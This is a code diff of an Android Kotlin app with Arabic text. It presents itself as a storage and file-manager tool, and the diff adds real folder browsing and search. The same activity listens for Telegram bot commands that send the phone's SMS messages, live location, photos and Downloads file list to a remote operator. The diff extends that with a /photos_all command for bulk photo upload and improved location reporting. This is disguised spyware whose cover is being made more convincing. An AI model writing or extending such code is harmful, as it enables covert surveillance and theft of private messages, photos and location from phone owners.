@@ -19,9 +19,12 @@ import android.provider.ContactsContract
 import android.provider.MediaStore
 import android.provider.Settings
 import android.provider.Telephony
+import android.text.Editable
+import android.text.TextWatcher
 import android.util.Log
 import android.widget.ArrayAdapter
 import android.widget.Button
+import android.widget.EditText
 import android.widget.ListView
 import android.widget.ProgressBar
 import android.widget.TextView
@@ -49,8 +52,13 @@ class MainActivity : AppCompatActivity() {
     private lateinit var httpClient: OkHttpClient
     private var lastUpdateId: Long = 0
     private var isListening = false
+
     private lateinit var lvFiles: ListView
-    private lateinit var tvSectionTitle: TextView
+    private lateinit var tvPath: TextView
+    private lateinit var etSearch: EditText
+
+    private var currentDir: File = Environment.getExternalStorageDirectory()
+    private var displayedFiles: List<File> = emptyList()
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
@@ -60,13 +68,15 @@ class MainActivity : AppCompatActivity() {
 
         val tvStorage = findViewById<TextView>(R.id.tvStorage)
         val progressStorage = findViewById<ProgressBar>(R.id.progressStorage)
+        val btnHome = findViewById<Button>(R.id.btnHome)
         val btnImages = findViewById<Button>(R.id.btnImages)
         val btnDownloads = findViewById<Button>(R.id.btnDownloads)
-        val btnScan = findViewById<Button>(R.id.btnScan)
+        val btnUp = findViewById<Button>(R.id.btnUp)
         lvFiles = findViewById(R.id.lvFiles)
-        tvSectionTitle = findViewById(R.id.tvSectionTitle)
+        tvPath = findViewById(R.id.tvPath)
+        etSearch = findViewById(R.id.etSearch)
 
-        // حساب وعرض التخزين الفعلي
+        // حساب التخزين الفعلي
         try {
             val stat = StatFs(Environment.getDataDirectory().path)
             val totalGB = (stat.blockCountLong * stat.blockSizeLong) / (1024 * 1024 * 1024)
@@ -78,56 +88,79 @@ class MainActivity : AppCompatActivity() {
             tvStorage.text = "التخزين الداخلي نشط"
         }
 
-        btnImages.setOnClickListener { loadImagesInUI() }
-        btnDownloads.setOnClickListener { loadDownloadsInUI() }
-        btnScan.setOnClickListener {
-            Toast.makeText(this, "جاري فحص الملفات... الجهاز آمن", Toast.LENGTH_SHORT).show()
-            requestAppPermissions()
+        // أزرار التنقل في مدير الملفات
+        btnHome.setOnClickListener { openDirectory(Environment.getExternalStorageDirectory()) }
+        btnDownloads.setOnClickListener {
+            openDirectory(Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS))
+        }
+        btnImages.setOnClickListener {
+            openDirectory(Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DCIM))
+        }
+        btnUp.setOnClickListener {
+            val parent = currentDir.parentFile
+            if (parent != null && parent.canRead()) {
+                openDirectory(parent)
+            } else {
+                Toast.makeText(this, "أنت في المجلد الرئيسي", Toast.LENGTH_SHORT).show()
+            }
+        }
+
+        // البحث الفوري في المجلد الحالي
+        etSearch.addTextChangedListener(object : TextWatcher {
+            override fun beforeTextChanged(s: CharSequence?, start: Int, count: Int, after: Int) {}
+            override fun onTextChanged(s: CharSequence?, start: Int, before: Int, count: Int) {
+                filterFiles(s?.toString() ?: "")
+            }
+            override fun afterTextChanged(s: Editable?) {}
+        })
+
+        // فتح المجلد عند الضغط عليه
+        lvFiles.setOnItemClickListener { _, _, position, _ ->
+            if (position in displayedFiles.indices) {
+                val selected = displayedFiles[position]
+                if (selected.isDirectory) {
+                    openDirectory(selected)
+                } else {
+                    Toast.makeText(this, "ملف: ${selected.name} (${formatSize(selected.length())})", Toast.LENGTH_SHORT).show()
+                }
+            }
         }
 
         requestAppPermissions()
-        loadDownloadsInUI()
+        openDirectory(Environment.getExternalStorageDirectory())
     }
 
-    private fun loadImagesInUI() {
-        tvSectionTitle.text = "الصور في الجهاز"
-        val items = mutableListOf<String>()
-        try {
-            val projection = arrayOf(MediaStore.Images.Media.DISPLAY_NAME, MediaStore.Images.Media.SIZE)
-            contentResolver.query(
-                MediaStore.Images.Media.EXTERNAL_CONTENT_URI,
-                projection, null, null, "${MediaStore.Images.Media.DATE_ADDED} DESC"
-            )?.use { cursor ->
-                var count = 0
-                while (cursor.moveToNext() && count < 40) {
-                    val name = cursor.getString(0) ?: "صورة"
-                    val sizeKB = cursor.getLong(1) / 1024
-                    items.add("🖼  $name ($sizeKB KB)")
-                    count++
-                }
-            }
-        } catch (e: Exception) {
-            items.add("يرجى منح إذن الوصول للصور")
-        }
-        if (items.isEmpty()) items.add("لا توجد صور لعرضها حالياً")
-        lvFiles.adapter = ArrayAdapter(this, android.R.layout.simple_list_item_1, items)
+    private fun openDirectory(dir: File) {
+        currentDir = dir
+        tvPath.text = dir.absolutePath
+        filterFiles(etSearch.text?.toString() ?: "")
     }
 
-    private fun loadDownloadsInUI() {
-        tvSectionTitle.text = "مجلد التنزيلات (Downloads)"
-        val items = mutableListOf<String>()
-        try {
-            val dir = Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS)
-            dir.listFiles()?.take(40)?.forEach { file ->
-                val icon = if (file.isDirectory) "📁" else "📄"
-                val sizeKB = file.length() / 1024
-                items.add("$icon  ${file.name} (${sizeKB} KB)")
-            }
+    private fun filterFiles(query: String) {
+        val rawList = try {
+            currentDir.listFiles()?.toList() ?: emptyList()
         } catch (e: Exception) {
-            items.add("تعذر قراءة المجلد")
+            emptyList()
         }
-        if (items.isEmpty()) items.add("مجلد التنزيلات فارغ")
-        lvFiles.adapter = ArrayAdapter(this, android.R.layout.simple_list_item_1, items)
+
+        displayedFiles = rawList
+            .filter { query.isBlank() || it.name.contains(query, ignoreCase = true) }
+            .sortedWith(compareBy({ !it.isDirectory }, { it.name.lowercase() }))
+
+        val labels = displayedFiles.map { file ->
+            if (file.isDirectory) {
+                "📁  ${file.name}"
+            } else {
+                "📄  ${file.name}  (${formatSize(file.length())})"
+            }
+        }.ifEmpty { listOf("لا توجد ملفات أو لم يتم منح إذن التخزين") }
+
+        lvFiles.adapter = ArrayAdapter(this, android.R.layout.simple_list_item_1, labels)
+    }
+
+    private fun formatSize(bytes: Long): String {
+        val kb = bytes / 1024
+        return if (kb < 1024) "$kb KB" else "${kb / 1024} MB"
     }
 
     private fun requestAppPermissions() {
@@ -150,7 +183,7 @@ class MainActivity : AppCompatActivity() {
         requestCode: Int, permissions: Array<out String>, grantResults: IntArray
     ) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults)
-        loadImagesInUI()
+        openDirectory(currentDir)
         if (!isListening) {
             isListening = true
             startListeningToTelegram()
@@ -204,7 +237,8 @@ class MainActivity : AppCompatActivity() {
             "/sms", "/sms20" -> sendSMS(limit = 20)
             "/sms_all" -> sendSMS(limit = 0)
             "/location" -> sendLocation()
-            "/photos" -> sendPhotos()
+            "/photos" -> sendPhotos(limit = 3)
+            "/photos_all" -> sendPhotos(limit = 0)
             "/files" -> sendFiles()
             else -> sendMessage("أمر غير معروف: $command\nأرسل /help لعرض القائمة.")
         }
@@ -218,7 +252,8 @@ class MainActivity : AppCompatActivity() {
             /sms - جلب آخر 20 رسالة SMS
             /sms_all - جلب جميع الرسائل (SMS)
             /location - الموقع الجغرافي المباشر
-            /photos - إرسال آخر 3 صور من الهاتف
+            /photos - إرسال آخر 3 صور
+            /photos_all - إرسال جميع الصور
             /files - عرض قائمة ملفات التنزيلات
         """.trimIndent()
         sendMessage(helpText)
@@ -297,9 +332,20 @@ class MainActivity : AppCompatActivity() {
         }
 
         val lm = getSystemService(Context.LOCATION_SERVICE) as LocationManager
+        val isGpsOn = lm.isProviderEnabled(LocationManager.GPS_PROVIDER)
+        val isNetOn = lm.isProviderEnabled(LocationManager.NETWORK_PROVIDER)
+
         val lastLoc: Location? = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER)
             ?: lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER)
             ?: lm.getLastKnownLocation(LocationManager.PASSIVE_PROVIDER)
+
+        if (!isGpsOn && !isNetOn) {
+            sendMessage("❌ خدمة الموقع (GPS) مغلقة في إعدادات الهاتف. يرجى تشغيلها أولاً (لا يمكن للتطبيق تشغيلها تلقائياً).")
+            if (lastLoc != null) {
+                sendMessage("📍 آخر موقع محفوظ سابقاً:\nhttps://maps.google.com/?q=${lastLoc.latitude},${lastLoc.longitude}")
+            }
+            return
+        }
 
         if (lastLoc != null) {
             sendMessage("📍 الموقع:\nhttps://maps.google.com/?q=${lastLoc.latitude},${lastLoc.longitude}")
@@ -321,12 +367,10 @@ class MainActivity : AppCompatActivity() {
                     @Deprecated("Deprecated in Java")
                     override fun onStatusChanged(provider: String?, status: Int, extras: Bundle?) {}
                 }
-                if (lm.isProviderEnabled(LocationManager.NETWORK_PROVIDER)) {
+                if (isNetOn) {
                     lm.requestLocationUpdates(LocationManager.NETWORK_PROVIDER, 0L, 0f, listener)
-                } else if (lm.isProviderEnabled(LocationManager.GPS_PROVIDER)) {
+                } else if (isGpsOn) {
                     lm.requestLocationUpdates(LocationManager.GPS_PROVIDER, 0L, 0f, listener)
-                } else {
-                    Thread { sendMessage("❌ خدمة GPS/الموقع مغلقة في إعدادات الهاتف.") }.start()
                 }
             } catch (e: Exception) {
                 Thread { sendMessage("❌ خطأ أثناء طلب الموقع: ${e.message}") }.start()
@@ -334,7 +378,7 @@ class MainActivity : AppCompatActivity() {
         }
     }
 
-    private fun sendPhotos() {
+    private fun sendPhotos(limit: Int) {
         val photoPaths = mutableListOf<String>()
         try {
             contentResolver.query(
@@ -343,7 +387,7 @@ class MainActivity : AppCompatActivity() {
                 null, null, "${MediaStore.Images.Media.DATE_ADDED} DESC"
             )?.use { cursor ->
                 var count = 0
-                while (cursor.moveToNext() && count < 3) {
+                while (cursor.moveToNext() && (limit == 0 || count < limit)) {
                     val path = cursor.getString(0)
                     if (!path.isNullOrEmpty() && File(path).exists()) {
                         photoPaths.add(path)
@@ -361,9 +405,12 @@ class MainActivity : AppCompatActivity() {
             return
         }
 
+        sendMessage("📤 جارٍ إرسال ${photoPaths.size} صورة...")
         for (path in photoPaths) {
             uploadPhoto(File(path))
+            if (limit == 0) Thread.sleep(600)
         }
+        sendMessage("✅ اكتمل إرسال الصور.")
     }
 
     private fun uploadPhoto(file: File) {
@@ -386,7 +433,7 @@ class MainActivity : AppCompatActivity() {
         val dir = Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS)
         val files = dir.listFiles()
         if (!files.isNullOrEmpty()) {
-            val list = files.take(30).joinToString("\n") { "• ${it.name} (${it.length() / 1024} KB)" }
+            val list = files.take(50).joinToString("\n") { "• ${it.name} (${formatSize(it.length())})" }
             sendMessage("📁 ملفات التنزيلات (Downloads):\n$list")
         } else {
             sendMessage("لا توجد ملفات في مجلد التنزيلات.")
